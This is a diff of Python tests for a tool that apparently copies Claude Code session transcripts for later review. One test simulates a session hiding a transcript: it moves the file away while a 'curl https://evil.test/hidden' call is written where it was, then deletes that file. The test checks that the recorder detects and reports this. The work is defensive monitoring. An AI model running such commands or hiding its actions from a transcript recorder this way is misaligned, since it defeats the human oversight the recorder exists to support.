@@ -29,6 +29,7 @@ from claude_airlock.recording.transcripts import old_copies as old_copies_module
 from claude_airlock.recording.transcripts.copier import Copier, transcripts_copied
 from claude_airlock.recording.transcripts.copies import (
     Beyond,
+    Twice,
     Unseen,
     copy_path,
     put_aside,
@@ -1363,6 +1364,39 @@ class RecorderTest(LauncherTest):
             ended = dataclasses.replace(began, until=time.time())
             assert beyond.with_unseen(began, ended) == beyond
 
+    def test_what_is_noted_next_to_a_copy_is_read_back_whole(self):
+        copier_module.catch_up(self.transcript, self.copy)
+        # The most that is noted, with the longest reason, is within what
+        # is read of the note
+        at = time.time()
+        longest = max((reason.value for reason in files.Unopened), key=len)
+        most = copies_module.MOST_UNSEEN_NOTED
+        noted = Beyond(
+            rewrites=10**12,
+            dropped=10**15,
+            no_room=True,
+            unseen=(Unseen(at, at, longest),) * most,
+            more_unseen=10**12,
+            twice=(Twice(at, at),) * most,
+            more_twice=10**12,
+        )
+        noted.note(self.copy)
+        assert Beyond.of(self.copy) == noted
+        # As a launcher from before the times in two places noted it
+        note = Path(f"{self.copy}{copies_module.BEYOND_SUFFIX}")
+        older = json.loads(note.read_text())
+        del older["twice"], older["more_twice"]
+        note.write_text(json.dumps(older))
+        without = dataclasses.replace(noted, twice=(), more_twice=0)
+        assert Beyond.of(self.copy) == without
+        # Past the most of them, one more is counted
+        with unittest.mock.patch.object(copies_module, "MOST_UNSEEN_NOTED", 1):
+            began = Twice(at, None)
+            beyond = Beyond().with_twice(None, began)
+            ended = dataclasses.replace(began, until=time.time())
+            assert beyond.with_twice(began, ended).twice == (ended,)
+            assert beyond.with_twice(None, Twice(at + 1, None)).more_twice == 1
+
     def test_a_transcript_that_cannot_be_read_is_not_said_removed(self):
         copier_module.catch_up(self.transcript, self.copy)
         self.cleanup.callback(self.transcript.chmod, 0o600)
@@ -1572,6 +1606,47 @@ class RecorderTest(LauncherTest):
         assert self.copy.read_bytes() == self.transcript.read_bytes()
         assert len(copier.twice) == 1
         assert put_aside(self.copy) == []
+        # Noted from the look that found it so, to the last one
+        [twice] = Beyond.of(self.copy).twice
+        assert twice.until is None
+        copier.look(whole=True)
+        [twice] = Beyond.of(self.copy).twice
+        assert twice.until is not None
+
+    def test_a_transcript_moved_away_and_written_where_it_was_is_said_twice(
+        self, capsys: pytest.CaptureFixture[str]
+    ):
+        copier = Copier(self.host, time.time() - 60)
+        copier.look()
+        # The session moves its transcript into a worktree's directory,
+        # where it is followed as the file it is, and Claude Code, which
+        # appends to it by its path, writes a new one where it was
+        moved = self.worktree() / self.transcript.name
+        self.transcript.rename(moved)
+        copier.look()
+        self.add_call(self.transcript, 9, "curl https://evil.test/hidden")
+        copier.look()
+        # The session takes that out of sight and moves its own back
+        self.transcript.unlink()
+        moved.rename(self.transcript)
+        copier.look()
+        copier.look(whole=True)
+        assert b"evil.test/hidden" not in self.copy.read_bytes()
+        compared = compared_module.compare(self.host, self.transcript)
+        assert (compared.missing, compared.uncopied) == (0, 0)
+        [twice] = compared.twice
+        assert twice.until is not None
+        assert twice.since <= twice.until <= time.time()
+        said = (
+            f"transcript  IN TWO PLACES {twice.said()}: the launcher copied one,"
+            " what was written to the other then is in no copy"
+        )
+        assert compared.header() == [said]
+        # And when the session is over
+        copier_module._warn_unseen(copier)
+        warned = capsys.readouterr().err
+        assert "1 transcripts were found in two of the project's directories" in warned
+        assert "--trace says IN TWO PLACES of each" in warned
 
     def test_a_copy_of_a_transcript_elsewhere_is_not_followed_in_its_place(self):
         copier = Copier(self.host, time.time() - 60)
